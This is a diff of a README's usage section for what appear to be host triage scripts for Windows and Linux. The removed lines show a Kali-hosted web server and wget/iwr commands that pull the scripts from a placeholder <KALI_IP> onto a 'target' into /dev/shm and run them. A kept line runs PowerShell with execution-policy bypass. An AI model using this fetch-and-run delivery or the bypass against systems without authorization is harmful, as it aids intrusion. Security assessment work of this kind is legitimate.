@@ -12,23 +12,16 @@ They exploit nothing, change nothing on the host, and never try a password, hash
 
 ## Usage
 
-On Kali, in the folder that holds the scripts:
-
-```bash
-python3 -m http.server 80
-```
-
-Windows target:
+Windows:
 
 ```powershell
-iwr http://<KALI_IP>/wincheck.ps1 -OutFile wincheck.ps1
 powershell -ep bypass -File .\wincheck.ps1
 ```
 
-Linux target:
+Linux:
 
 ```bash
-cd /dev/shm && wget http://<KALI_IP>/lincheck.sh && sh lincheck.sh
+sh lincheck.sh
 ```
 
 No flags. The plain run does every check. Triage takes about 100 seconds on Windows and about 30 seconds on Linux,
